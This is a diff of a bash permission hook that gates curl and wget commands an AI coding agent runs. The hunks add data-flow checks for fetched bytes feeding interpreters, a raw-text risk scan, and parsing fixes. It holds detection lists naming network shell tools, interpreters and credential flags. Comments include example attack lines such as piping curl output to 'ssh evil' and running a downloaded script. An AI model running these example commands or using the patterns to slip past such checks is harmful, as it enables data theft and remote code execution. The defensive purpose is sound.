@@ -8,15 +8,22 @@
 #   * curl (not wget) to ANY host when it is a pure read-only probe: GET/HEAD
 #     only, no data/upload/auth/cookie flags, no env expansion anywhere, no
 #     substitutions, plus all the shared gates above  -> allow (no prompt)
-#   * a CLEAR risk -> ask: a secret path; output reaching a shell, interpreter or
-#     network tool; data, credentials, cookies, secret-named env, a substituted
-#     value or rerouting sent to a non-localhost host; env hijack (PATH, LD_*...);
-#     a command the lexer cannot follow
+#   * a CLEAR risk -> ask: a secret path; fetched bytes FEEDING a shell,
+#     interpreter or network tool (a pipe stage after curl or after a `$(curl)`
+#     placeholder, an xargs that runs anything but a formatter, a file curl wrote
+#     and an interpreter then names, an inline python/node script that fails its
+#     scan while curl feeds it); data, credentials, cookies, secret-named env, a
+#     substituted value or rerouting sent to a non-localhost host; env hijack
+#     (PATH, LD_*...); an unparseable command whose raw text shows one of these
 #   * anything else it cannot vouch for -> no opinion, so Claude Code's normal
 #     flow decides (the auto mode classifier, or a prompt in default mode): local
 #     writes, wget downloads, unknown companions like `npm test`, remote non-GET
-#     methods, unresolvable hosts. Changed 2026-09-15: these used to ask, and a
-#     hook `ask` vetoes the classifier, so routine work prompted every time.
+#     methods, unresolvable hosts, an interpreter that merely shares the line
+#     (`node dev-server & sleep 4; curl localhost/...`), a heredoc the lexer
+#     cannot follow. Changed 2026-09-15 (writes, wget, unknown companions) and
+#     2026-11-08 (interpreter companions and lexer failures): these used to ask,
+#     and a hook `ask` vetoes the classifier, so routine work prompted every
+#     time -- a 60-day audit found 73 asks of which 65 were false and approved.
 #   * commands that don't INVOKE curl/wget             -> no opinion
 # Deny rules still win over this hook's `ask`. Deferring never exits early: every
 # clear-risk gate still runs after an earlier check has deferred, and a deferred
@@ -36,7 +43,7 @@
 
 cmd="$(jq -r '.tool_input.command // empty')"
 [ -z "$cmd" ] && exit 0
-printf '%s' "$cmd" | grep -Eq '(^|[;&|(]|(^|[[:space:]])(do|then|else|if|elif|while|until)[[:space:]])[[:space:]]*([A-Za-z_][A-Za-z0-9_]*=[^[:space:]]*[[:space:]]+)*(curl|wget)([[:space:]]|$)' || exit 0   # curl/wget at command position (VAR= prefixes engage too; section 4 asks on them)
+printf '%s' "$cmd" | grep -Eq '(^|[;&|(`]|(^|[[:space:]])(do|then|else|if|elif|while|until)[[:space:]])[[:space:]]*([A-Za-z_][A-Za-z0-9_]*=[^[:space:]]*[[:space:]]+)*(curl|wget)([[:space:]]|$)' || exit 0   # curl/wget at command position (VAR= prefixes engage too; section 4 asks on them)
 
 emit() { printf '%s' "{\"hookSpecificOutput\":{\"hookEventName\":\"PreToolUse\",\"permissionDecision\":\"$1\",\"permissionDecisionReason\":\"$2\"}}"; exit 0; }
 ASK="curl/wget command could not be parsed safely - confirm before running."
@@ -53,6 +60,58 @@ finish() { [ "$defer" -eq 1 ] && exit 0; emit allow "$1"; }
 # the consumer of a substitution, they are a clear risk rather than a deferral.
 interp=" sh bash zsh dash ksh fish csh tcsh eval exec source . command builtin env sudo doas nohup xargs python python2 python3 perl ruby php node nodejs deno bun osascript nc ncat netcat socat ssh scp sftp rsync telnet ftp openssl "
 is_interp() { case "$interp" in *" $1 "*) return 0 ;; esac; return 1; }
+# Read-only companions (section 4 allowlist). Also used to judge what xargs runs.
+roset=" bat base64 basename cat cd cksum column comm cmp cut date df diff dirname du echo egrep false fgrep file grep head hexdump jq ls md5sum nl od pbcopy printenv printf pwd readlink realpath rev rg seq sha256sum shasum sleep sort stat strings tac tail test [ [[ : tr tree true type uniq wc which xxd "
+# xargs runs whatever command word follows its options, with the piped bytes as
+# ARGUMENTS. After a curl those bytes are remote-controlled, so even a reader
+# like `xargs cat` would open whatever paths the response names; only commands
+# that treat their arguments as data, never as paths or programs, are safe
+# (`xargs -I{} printf` is a formatter). Returns 0 when the command word is NOT
+# in that set (= treat as an interpreter). Options are skipped as whole tokens,
+# plus `{}` and a bare number (the separated forms of -I / -n).
+xargs_safe=" printf echo basename dirname test [ seq true false : "
+xargs_risky() {
+  local tok w=""
+  for tok in $1; do
+    case "$tok" in xargs|-*|'{}'|[0-9]*) continue ;; *) w=${tok##*/}; break ;; esac
+  done
+  [ -z "$w" ] && return 0                                   # no command word: `xargs` alone runs echo on unknown input
+  case "$xargs_safe" in *" $w "*) return 1 ;; esac
+  return 0
+}
+# Textual risk scan for commands the lexer cannot follow (heredocs, $'..',
+# $((..)), backticks). Structure is unknown there, so the hook can never vouch
+# (soft), but it should still ASK when the raw text shows a clear risk: fetched
+# bytes piped into an interpreter, a curl substitution, data/auth/cookie/cert/
+# proxy/config flags, or credential-looking words. Anything else defers to the
+# normal flow. Until 2026-11-08 every unparseable command asked, and a 60-day
+# audit showed 28 such asks, every one approved: heredoc scripts that merely
+# contained the word curl, and `python3 - <<EOF` readers of a downloaded file.
+rawrisk() {
+  local ipat cspans subs_risky
+  ipat=$(printf '%s' "$interp" | sed -E 's/^ +| +$//g; s/ +/|/g; s/\./\\./g; s/\|xargs\|/|/')
+  # curl spans: from each curl/wget word to the end of its line or the next
+  # ;|&. Flag scans run on these only; run on the whole text, `tr -d`, `grep -c`
+  # and `sed -E` in the surrounding script read as curl data/cookie/cert flags.
+  cspans=$(printf '%s' "$cmd" | grep -oE '(^|[[:space:];&|(])(curl|wget)([[:space:]][^|;&]*)?')
+  printf '%s' "$cmd" | grep -Eq "(curl|wget)[^|;&]*\|[[:space:]]*($ipat)([^[:alnum:]_.-]|$)" && emit ask "$ASK_EXEC"
+  # xargs after a curl pipe is judged by the command it runs.
+  while IFS= read -r xs; do
+    [ -n "$xs" ] && xargs_risky "$xs" && emit ask "$ASK_EXEC"
+  done <<< "$(printf '%s' "$cmd" | grep -oE '(curl|wget)[^|;&]*\|[[:space:]]*xargs[^|;&]*' | sed -E 's/^.*\|[[:space:]]*xargs/xargs/')"
+  # `$(curl ...)` is only a risk when its consumer is not inert; the inert
+  # consumers (assignment, echo/printf with any leading text, a test) are erased
+  # before the scan. The curl|interp check above already ran, so erasing
+  # `echo "label $(curl` cannot hide a `| sh` inside the body.
+  subs_risky=$(printf '%s' "$cmd" \
+    | sed -E 's/[A-Za-z_][A-Za-z0-9_]*=\$\((curl|wget)/ /g; s/(echo|printf|test|\[\[?)[[:space:]]+[^;|&$]*\$\((curl|wget)/ /g')
+  printf '%s' "$subs_risky" | grep -Eq '\$\([[:space:]]*(curl|wget)([[:space:]]|$)|`[[:space:]]*(curl|wget)([[:space:]]|$)' && emit ask "$ASK_EXEC"
+  printf '%s' "$cspans" | grep -Eq '(^|[[:space:]])(--data[a-z-]*|--form[a-z-]*|--json|--upload-file|--user|--oauth2-bearer|--netrc[a-z-]*|--aws-sigv4|--cert|--key|--cookie|--cookie-jar|--proxy|--preproxy|--connect-to|--resolve|--config|--variable|--expand-[a-z-]+)([[:space:]]|=|$)' && emit ask "$ASK_OUT"
+  printf '%s' "$cspans" | grep -Eq '(^|[[:space:]])-[A-Za-z]*[dFuTKbcEx]([A-Za-z]*)?([[:space:]]|$)' && emit ask "$ASK_OUT"
+  printf '%s' "$cspans" | grep -Eq '(^|[[:space:]])(-H|--header)([[:space:]]*=?[[:space:]]*)@' && emit ask "$ASK_OUT"
+  printf '%s' "$cspans" | grep -Eiq 'authorization[: ]|x-api-key|api[-_]?key=|access_token=|client_secret=|bearer |cookie[: =]' && emit ask "$ASK_OUT"
+  return 0
+}
 # Variables a child process reads to decide what to run, load or where to connect.
 hijack() {
   case "$1" in
@@ -138,7 +197,7 @@ nosq=$(strip "s/'[^']*'//g")
 # the body early), $'..', $((..)), unbalanced quotes or parens. Comments are
 # skipped to end of line, as the shell does, so a `)` inside one is inert. Any
 # other consumer defers, except command position or a shell/interpreter: ask.
-printf '%s' "$nosq" | grep -q '`' && emit ask "$ASK"
+printf '%s' "$nosq" | grep -q '`' && { soft; rawrisk; }   # backtick bodies are never lifted: cannot vouch, ask only on textual risk
 LEX='
 function reset(k) { hc[k] = 0; first[k] = ""; word[k] = ""; ws[k] = 1 }
 BEGIN { RS = sprintf("%c", 2); NL = sprintf("%c", 1); US = sprintf("%c", 3); SQ = sprintf("%c", 39) }
@@ -184,7 +243,11 @@ BEGIN { RS = sprintf("%c", 2); NL = sprintf("%c", 1); US = sprintf("%c", 3); SQ 
   printf "%s%s%s%s", (bad ? "BAD" : "OK"), RS, buf[0], out
 }'
 lexed=$(printf '%s' "$ucmd" | tr '\n' '\001' | awk "$LEX")
-[ "${lexed%%$'\002'*}" = OK ] || emit ask "$ASK"
+# A failed lex used to ask outright. Now it defers (never allow) and asks only on
+# textual risk; every later gate still runs on the best-effort segmentation and
+# can only add asks, never an allow (finish() exits silently once deferred).
+lex_ok=1
+[ "${lexed%%$'\002'*}" = OK ] || { lex_ok=0; soft; rawrisk; }
 lexed=${lexed#*$'\002'}
 masked=${lexed%%$'\002'*}
 subs=${lexed#"$masked"}
@@ -199,7 +262,11 @@ if [ -n "$subs" ]; then
     case "$use" in
       =|echo|printf|for|test|\[|\[\[) ;;
       curl|wget) argsubs=$((argsubs + 1)) ;;          # a value flowing INTO a request (section 6)
-      *) { [ "$use" = "!" ] || is_interp "${use##*/}"; } && emit ask "$ASK_EXEC"
+      *) [ "$use" = "!" ] && emit ask "$ASK_EXEC"
+         # xargs as the consumer is judged in 4a by the command it runs
+         # (`xargs -I{} printf ... "$(grep ...)"` is a formatter); any other
+         # interpreter consuming a substitution asks.
+         [ "${use##*/}" != xargs ] && is_interp "${use##*/}" && emit ask "$ASK_EXEC"
          soft ;;
     esac
     noq="$noq"$'\n'"$(unq "$body")"
@@ -308,11 +375,25 @@ printf '%s' "$cmd" | grep -Eq "$secret" && emit ask "$ASK_SECRET"
 
 # (4) companion allowlist: every command-position program must be curl/wget, a
 # read-only tool, GITRO, or one of the vetted readers handled case-by-case.
-roset=" bat base64 basename cat cd cksum column comm cmp cut date df diff dirname du echo egrep false fgrep file grep head hexdump jq ls md5sum nl od pbcopy printenv printf pwd readlink realpath rev rg seq sha256sum shasum sleep sort stat strings tac tail test [ [[ : tr tree true type uniq wc which xxd "
-safe="${roset}curl wget GITRO "
+safe="${roset}curl wget GITRO "   # roset is defined near the top, beside is_interp
 saw_sedawk=0
 saw_node=0
 saw_python=0
+interp_segs=""                       # unvetted interpreter companions, judged by data flow in 4a
+py_segs=""; node_segs=""             # vetted inline forms; 4a records whether curl feeds them
+py_fed=0; node_fed=0
+# Inline forms the 4b/4c scans can vet. Anything else is an unvetted interpreter.
+py_inline() {
+  printf '%s' "$1" | grep -Eq '^python[0-9.]*[[:space:]]+-m[[:space:]]+json\.tool([[:space:]]+--(indent|sort-keys|compact|no-ensure-ascii)([[:space:]]+[0-9]+)?)*[[:space:]]*$' && return 0
+  printf '%s' "$1" | grep -Eq '(^|[[:space:]])-[A-Za-z]*c([[:space:]]|$)' || return 1
+  printf '%s' "$1" | grep -Eq '(^|[[:space:]])-[A-Za-z]*[mi]|(^|[[:space:]])-([[:space:]]|$)|(^|[[:space:]])--' && return 1
+  return 0
+}
+node_inline() {
+  printf '%s' "$1" | grep -Eq '(^|[[:space:]])(-e|-p|--eval|--print)([[:space:]]|=|$)' || return 1
+  printf '%s' "$1" | grep -Eq '(^|[[:space:]])(-r|--require|-i|--interactive|--input-type|--eval-file|--experimental[A-Za-z-]*|--allow-[A-Za-z-]*|--permission|--import)([[:space:]]|=|$)' && return 1
+  return 0
+}
 numvars=" "                          # names assigned a bare integer in THIS command
 while IFS= read -r seg; do
   seg=$(peel "$seg")
@@ -377,38 +458,122 @@ while IFS= read -r seg; do
     python|python2|python3|python[0-9].[0-9]|python[0-9].[0-9][0-9])
       # The stdin JSON pretty-printer is vouched on its own, flags and all.
       printf '%s' "$seg" | grep -Eq '^python[0-9.]*[[:space:]]+-m[[:space:]]+json\.tool([[:space:]]+--(indent|sort-keys|compact|no-ensure-ascii)([[:space:]]+[0-9]+)?)*[[:space:]]*$' && continue
-      # Otherwise ONLY the inline `-c <script>` form, and only once the 4c scan
-      # clears the script. Same precedent as node -e above: allow-readonly-python.sh
-      # already vouches this exact shape standalone, but it bails on any pipeline,
-      # so reading a localhost response through python could only ever ask. A
-      # script file, -m, -i or bare `-` cannot be vetted and keeps asking.
-      printf '%s' "$seg" | grep -Eq '(^|[[:space:]])-[A-Za-z]*c([[:space:]]|$)' || emit ask "$ASK_EXEC"
-      printf '%s' "$seg" | grep -Eq '(^|[[:space:]])-[A-Za-z]*[mi]|(^|[[:space:]])-([[:space:]]|$)|(^|[[:space:]])--' && emit ask "$ASK_EXEC"
-      saw_python=1
-      continue ;;
+      # Otherwise ONLY the inline `-c <script>` form is vetted (by the 4c scan).
+      # Same precedent as node -e below: allow-readonly-python.sh already vouches
+      # this exact shape standalone, but it bails on any pipeline, so reading a
+      # localhost response through python could only ever ask. A script file,
+      # -m, -i or bare `-` cannot be vetted: it is an unvetted interpreter, judged
+      # by the data-flow check after this loop (ask if fed by curl, else defer).
+      if py_inline "$seg"; then saw_python=1; py_segs="$py_segs"$'\n'"$seg"; continue; fi
+      interp_segs="$interp_segs"$'\n'"$seg"; soft; continue ;;
     # `node -e '<script>'` is ALREADY covered by the user's Bash(node:*) allow
     # rule; this hook is the only thing that asks, purely because the node sits in
     # a curl pipeline. But a hook allow bypasses deny rules where a static allow
     # does not, so the vouch must be stricter than Bash(node:*): only the inline
     # -e/-p form, and only after the saw_node scan below clears the script. Script
-    # files, -r preload and -i cannot be vetted and keep asking.
+    # files, -r preload and -i are unvetted interpreters (data-flow check below).
     node|nodejs)
-      printf '%s' "$seg" | grep -Eq '(^|[[:space:]])(-e|-p|--eval|--print)([[:space:]]|=|$)' || emit ask "$ASK_EXEC"
-      printf '%s' "$seg" | grep -Eq '(^|[[:space:]])(-r|--require|-i|--interactive|--input-type|--eval-file|--experimental[A-Za-z-]*|--allow-[A-Za-z-]*|--permission|--import)([[:space:]]|=|$)' && emit ask "$ASK_EXEC"
-      saw_node=1
-      continue ;;
+      if node_inline "$seg"; then saw_node=1; node_segs="$node_segs"$'\n'"$seg"; continue; fi
+      interp_segs="$interp_segs"$'\n'"$seg"; soft; continue ;;
   esac
   case "$safe" in
     *" $prog "*) ;;
-    *) { is_interp "$prog" || [ "${prog#\$}" != "$prog" ]; } && emit ask "$ASK_EXEC"   # shell / interpreter / network tool / `$(...)` run as a command
-       soft ;;                       # unknown executable or writer: not vouched, defer
+    *)
+      # `$word` at command position is a variable run as a command. A `$(curl)`
+      # there was already asked in section 1; any other variable is opaque and
+      # defers (`AB=/tmp/ab.sh; $AB eval ...` was a daily false ask).
+      [ "${prog#\$}" != "$prog" ] && { soft; continue; }
+      # xargs running an argument-as-data command (printf, basename...) is a
+      # plain read-only companion; anything else it runs makes it an
+      # unvetted interpreter for the data-flow check.
+      if [ "$prog" = xargs ]; then
+        xargs_risky "$seg" || continue
+        interp_segs="$interp_segs"$'\n'"$seg"; soft; continue
+      fi
+      # An interpreter / shell / network tool as a companion is a clear risk ONLY
+      # when fetched bytes can reach it; that is decided by the data-flow check
+      # below. Here it is merely not vouched. (Until 2026-11-08 any such
+      # companion asked outright; a 60-day audit found 34 asks, 33 approved,
+      # mostly `node dev-server & sleep 4; curl localhost/...` smoke checks.)
+      is_interp "$prog" && interp_segs="$interp_segs"$'\n'"$seg"
+      soft ;;                        # unknown executable or writer: not vouched, defer
   esac
 done <<< "$segs"
+
+# (4a) data flow from curl into an unvetted interpreter -> ask. Two channels:
+#   * a PIPELINE in which an interpreter stage comes after a curl/wget stage, or
+#     after a stage holding a `$(curl ...)` placeholder (`echo "$(curl x)" | ssh`);
+#     pipelines are re-split here because `segs` lost the |-vs-; distinction, and
+#     the lifted substitution bodies are their own pipelines, so `$(curl x | sh)`
+#     is judged the same way;
+#   * a FILE: curl wrote a path (-o / >) and an unvetted interpreter segment names
+#     that same path (`curl -o /tmp/a.py URL; python3 /tmp/a.py`).
+# Vetted inline python -c / node -e stages are excluded: sections 4b/4c scan them.
+# Write targets of the CURL segments only (cnoq): a companion's own log redirect
+# (`node dev > /tmp/dev.log &`) is not a curl output and must not count.
+wtargets=$(printf '%s' "$cnoq" | grep -oE '(-o|--output)[[:space:]]+[^[:space:]]+' | sed -E 's/^(-o|--output)[[:space:]]+//' | grep -v '^/dev/null$')
+wtargets="$wtargets"$'\n'"$(printf '%s' "$cnoq" | sed -E 's/[12]?>>?[[:space:]]*\/dev\/null//g; s/[0-9]*>&[0-9-]+//g' | grep -oE '[0-9&]*>>?[[:space:]]*[^[:space:];&|<>]+' | sed -E 's/^[0-9&]*>>?[[:space:]]*//')"
+names_wtarget() { # <segment> -> 0 when the segment mentions a curl write target
+  local wt
+  while IFS= read -r wt; do
+    [ -z "$wt" ] && continue
+    case " $1 " in *" $wt "*|*"=$wt "*) return 0 ;; esac
+  done <<< "$wtargets"
+  return 1
+}
+while IFS= read -r iseg; do
+  [ -n "$iseg" ] && names_wtarget "$iseg" && emit ask "$ASK_EXEC"
+done <<< "$interp_segs"
+while IFS= read -r iseg; do
+  [ -n "$iseg" ] && names_wtarget "$iseg" && py_fed=1
+done <<< "$py_segs"
+while IFS= read -r iseg; do
+  [ -n "$iseg" ] && names_wtarget "$iseg" && node_fed=1
+done <<< "$node_segs"
+# Pipelines are rebuilt from the lexer FRAMES (frame 0 plus every lifted body)
+# with quote CHARACTERS deleted but their content kept: noq would have erased a
+# quoted `"$(curl x)"` placeholder along with its quotes, hiding the curl stage
+# of `echo "$(curl x)" | ssh evil cat`. Quoted text at command position is rare
+# and can only add an ask, never an allow.
+flowsrc=$(printf '%s' "$frames" | tr -d "'\"" | tr '\001' '\n' \
+  | sed -E 's/[12]?>>?[[:space:]]*\/dev\/null//g; s/[0-9]*>&[0-9-]+//g; s/&>[[:space:]]*\/dev\/null//g; s/[0-9]*<[[:space:]]*[^[:space:];&|]+//g' \
+  | tr -d '(){}')
+while IFS= read -r pl; do
+  [ -z "$pl" ] && continue
+  curl_seen=0
+  while IFS= read -r st; do
+    st=$(peel "$st")
+    [ -z "$st" ] && continue
+    if printf '%s' "$st" | grep -Eq '(^|[[:space:]=])\$(curl|wget)([[:space:]]|$)'; then
+      curl_seen=1
+      # the stage holding the placeholder consumes it; xargs there is judged by
+      # what it runs (other interpreters asked in section 1 already)
+      pp=$(printf '%s' "$st" | sed -E 's/^([A-Za-z_][A-Za-z0-9_]*=[^[:space:]]*[[:space:]]+)+//'); pp=${pp%%[[:space:]]*}; pp=${pp##*/}
+      [ "$pp" = xargs ] && xargs_risky "$st" && emit ask "$ASK_EXEC"
+      continue
+    fi
+    st=$(printf '%s' "$st" | sed -E 's/^([A-Za-z_][A-Za-z0-9_]*=[^[:space:]]*[[:space:]]+)+//')
+    p=${st%%[[:space:]]*}; p=${p##*/}
+    case "$p" in
+      curl|wget) curl_seen=1; continue ;;
+    esac
+    [ "$curl_seen" -eq 1 ] || continue
+    case "$p" in
+      python|python2|python3|python[0-9].[0-9]|python[0-9].[0-9][0-9]) py_inline "$st" && py_fed=1 || emit ask "$ASK_EXEC" ;;
+      node|nodejs) node_inline "$st" && node_fed=1 || emit ask "$ASK_EXEC" ;;
+      xargs) xargs_risky "$st" && emit ask "$ASK_EXEC" ;;
+      *) is_interp "$p" && emit ask "$ASK_EXEC" ;;
+    esac
+  done <<< "$(printf '%s' "$pl" | tr '|' '\n')"
+done <<< "$(printf '%s' "$flowsrc" | sed -E 's/\|\||&&/;/g' | awk '{ gsub(/[;&]/, "\n"); print }')"
 
 # sed/awk can hide a write or an exec inside their quoted script, which the flag
 # check above cannot see. Scan every quoted string; over-bailing here only costs
 # a prompt, while under-bailing would grant a hidden write.
-if [ "$saw_sedawk" -eq 1 ]; then
+# Skipped when the lexer failed: that command can never be allowed anyway
+# (deferred), and on unparsed heredoc text this scan only turned a defer into a
+# false ask; rawrisk already covers the textual risks there.
+if [ "$saw_sedawk" -eq 1 ] && [ "$lex_ok" -eq 1 ]; then
   # Spans come from the lexer's frames (section 1), never the raw command. A raw
   # scan pairs quotes across nesting, and it also scanned text that is no script
   # at all: `echo "title: $(... | sed 's/x//') | h1"` read the echo label's ` | `
@@ -417,9 +582,24 @@ if [ "$saw_sedawk" -eq 1 ]; then
   # anywhere are scanned (a frame without the word cannot run either). Newlines
   # inside a frame are \001, so a multi-line span stays whole and comes back
   # with SPACES for its newlines.
-  scripts=$(printf '%s\n' "$frames" | grep -E '(^|[^[:alnum:]_.-])(sed|awk|gawk|nawk)([^[:alnum:]_.-]|$)' | grep -oE "'[^']*'|\"[^\"]*\"" | tr '\001' ' ')
+  # Only the quoted tokens that are ARGUMENTS of the sed/awk word are scanned:
+  # the program word followed by any run of flags, VAR=value tokens and quoted
+  # strings (so `-e 'p' -e 'w x'` and `-v OFS=, '{...}'` are both covered). A
+  # frame-wide scan read `gh api --jq '.a | .b'` in the same frame as an awk
+  # pipe and asked. If nothing adjacent is found (unquoted script, odd layout),
+  # fall back to the frame-wide scan, so the change can only remove asks for
+  # scripts that were never sed/awk's.
+  sedframes=$(printf '%s\n' "$frames" | grep -E '(^|[^[:alnum:]_.-])(sed|awk|gawk|nawk)([^[:alnum:]_.-]|$)')
+  # The surrounding quote characters are dropped so that `^` in the scan means
+  # "start of script": kept, `sed -e 'w /tmp/x'` began with a quote, matched no
+  # boundary and was vouched -- a silent write (found by the 2026-11-08 corpus;
+  # same bug the pipeline hook had).
+  scripts=$(printf '%s\n' "$sedframes" | grep -oE "(^|[^[:alnum:]_.-])(sed|awk|gawk|nawk)([[:space:]]+(-[A-Za-z]+|[A-Za-z_][A-Za-z0-9_]*=('[^']*'|\"[^\"]*\"|[^[:space:]]*)|'[^']*'|\"[^\"]*\"))+" | grep -oE "'[^']*'|\"[^\"]*\"" | tr '\001' ' ' | sed -E "s/^['\"]//; s/['\"]\$//")
+  [ -z "$scripts" ] && scripts=$(printf '%s\n' "$sedframes" | grep -oE "'[^']*'|\"[^\"]*\"" | tr '\001' ' ' | sed -E "s/^['\"]//; s/['\"]\$//")
   printf '%s' "$scripts" | grep -Eq 'system[[:space:]]*\(|getline|fflush[[:space:]]*\(|close[[:space:]]*\(|ENVIRON|/dev/std(in|out|err)|print[a-z]*[^;{}]*[>|]|>>|[[:space:]]\|[[:space:]]' && emit ask "$ASK_EXEC"
-  printf '%s' "$scripts" | grep -Eq '([;{}!$/0-9]|[[:space:]])[[:space:]]*[wWrR][[:space:]]+[^[:space:];]|([;{}!$/0-9]|[[:space:]])[[:space:]]*e([[:space:]]|$)|s/[^/]*/[^/]*/[a-zA-Z0-9]*[we]|s\|[^|]*\|[^|]*\|[a-zA-Z0-9]*[we]' && emit ask "$ASK_EXEC"
+  # s/// parsing skips ESCAPED delimiters: `s/https:\/\/host//` is one
+  # substitution whose replacement is empty, not an `e` flag on `s/https:\//`.
+  printf '%s' "$scripts" | grep -Eq '(^|[;{}!$/0-9]|[[:space:]])[[:space:]]*[wWrR][[:space:]]+[^[:space:];]|[0-9$][wWrR]/|(^|[;{}!$/0-9]|[[:space:]])[[:space:]]*e([[:space:]]|$)|s/([^/\\]|\\.)*/([^/\\]|\\.)*/[a-zA-Z0-9]*[we]|s\|([^|\\]|\\.)*\|([^|\\]|\\.)*\|[a-zA-Z0-9]*[we]' && emit ask "$ASK_EXEC"
 fi
 
 # (4b) vet an inline node script. Scanned against the RAW command, because noq has
@@ -440,7 +620,11 @@ if [ "$saw_node" -eq 1 ]; then
   # produces: node -e "...require(\"fs\")..." reaches this scan with the backslashes
   # still attached, and must not read as a non-whitelisted module.
   ok_req=$(printf '%s' "$flat" | grep -oE "require[[:space:]]*\([[:space:]]*\\\\?[\"'](fs|path|url|querystring|util|buffer|crypto|string_decoder|zlib)\\\\?[\"'][[:space:]]*\)" | wc -l | tr -d ' ')
-  [ "$tot_req" -ne "$ok_req" ] && emit ask "$ASK_EXEC"
+  # A script that fails the scan is a clear risk only when curl FEEDS it (pipe or
+  # written file, recorded in 4a); otherwise it is just not vouched: defer. The
+  # secret-path check below stays a hard ask either way.
+  node_fail() { [ "$node_fed" -eq 1 ] && emit ask "$ASK_EXEC"; soft; }
+  [ "$tot_req" -ne "$ok_req" ] && node_fail
   # exec / spawn / native / thread escapes
   nd='child_process|execSync|execFileSync|spawnSync|worker_threads|cluster|inspector|dlopen|process\.binding|vm\.|node:'
   # fs writers reachable through the whitelisted require("fs")
@@ -453,7 +637,7 @@ if [ "$saw_node" -eq 1 ]; then
   # Whitespace-tolerant because `flat` has turned the script's newlines into spaces,
   # so `process\n.cwd()` arrives here as `process .cwd()`.
   nd="$nd"'|process[[:space:]]*[.[]'
-  printf '%s' "$flat" | grep -Eq "$nd" && emit ask "$ASK_EXEC"
+  printf '%s' "$flat" | grep -Eq "$nd" && node_fail
   printf '%s' "$flat" | grep -Eq "$secret" && emit ask "$ASK_SECRET"
 fi
 
@@ -474,14 +658,15 @@ if [ "$saw_python" -eq 1 ]; then
   pd="$pd"'|eval[[:space:]]*\(|exec[[:space:]]*\(|compile[[:space:]]*\(|getattr|setattr|delattr|globals[[:space:]]*\(|locals[[:space:]]*\(|vars[[:space:]]*\(|breakpoint|__[A-Za-z_]+__'
   pd="$pd"'|sys\.(modules|path|_getframe|settrace|setprofile|addaudithook|exc_info)'
   pd="$pd"'|\.write[[:space:]]*\(|\.writelines|\.write_text|\.write_bytes|\.truncate[[:space:]]*\(|\.unlink[[:space:]]*\(|\.rmdir[[:space:]]*\(|\.mkdir[[:space:]]*\(|\.rename[[:space:]]*\(|\.replace[[:space:]]*\(|\.touch[[:space:]]*\(|\.chmod[[:space:]]*\(|\.symlink_to|\.hardlink_to|\.rmtree'
-  printf '%s' "$flat" | grep -Eq "$pd" && emit ask "$ASK_EXEC"
+  py_fail() { [ "$py_fed" -eq 1 ] && emit ask "$ASK_EXEC"; soft; }   # same rule as node_fail
+  printf '%s' "$flat" | grep -Eq "$pd" && py_fail
   # open() in a write/append/exclusive/update mode. Anchored to the open( call,
   # not to any quoted token, so `d["a"]` is not read as mode 'a'. Read modes
   # carry no w|a|x|+, so open(p) and open(p,'r') pass. The optional backslash is
   # load-bearing, same as the node require() scan: a double-quoted shell argument
   # delivers the script as open(\"/tmp/o\",\"w\"), and without it the mode literal
   # fails to match and a WRITE reaches allow.
-  printf '%s' "$flat" | grep -Eq "open[[:space:]]*\([^)]*\\\\?[\"'][rbtU]*[wax+][rwaxbt+U]*\\\\?[\"']" && emit ask "$ASK_EXEC"
+  printf '%s' "$flat" | grep -Eq "open[[:space:]]*\([^)]*\\\\?[\"'][rbtU]*[wax+][rwaxbt+U]*\\\\?[\"']" && py_fail
   printf '%s' "$flat" | grep -Eq "$secret" && emit ask "$ASK_SECRET"
 fi
 
@@ -491,7 +676,11 @@ fi
 # (a value with inner spaces, like a header, is not a whole-token URL). Then
 # scheme-less loopback authorities are normalized to scheme form. Bare
 # non-loopback hosts stay unmatched and fall through to the strict remote tier.
-qurls=$(printf '%s' "$cmd" | grep -oE "[\"'](https?://[^\"'[:space:]]+|(localhost|127\.0\.0\.1|\[::1\]|::1)(:[0-9]+)?(/[^\"'[:space:]]*)?)[\"']" | tr -d "\"'")
+# A quoted URL counts only when it stands as an argument (preceded by start,
+# whitespace or `=`): a URL inside a JSON body (`-d '["https://example.com"]'`)
+# used to be read as a remote TARGET and pushed a localhost POST into the
+# strict remote tier.
+qurls=$(printf '%s' "$cmd" | grep -oE "(^|[[:space:]=])[\"'](https?://[^\"'[:space:]]+|(localhost|127\.0\.0\.1|\[::1\]|::1)(:[0-9]+)?(/[^\"'[:space:]]*)?)[\"']" | sed -E 's/^[[:space:]=]//' | tr -d "\"'")
 cmd_urls=$(printf '%s' "$noq $qurls" | sed -E 's#(^|[[:space:]=(])(localhost|127\.0\.0\.1|\[::1\]|::1)#\1http://\2#g')
 urls=$(printf '%s' "$cmd_urls" | grep -oE "https?://[^[:space:]\"'\`)|;&>]+")
 remote=0
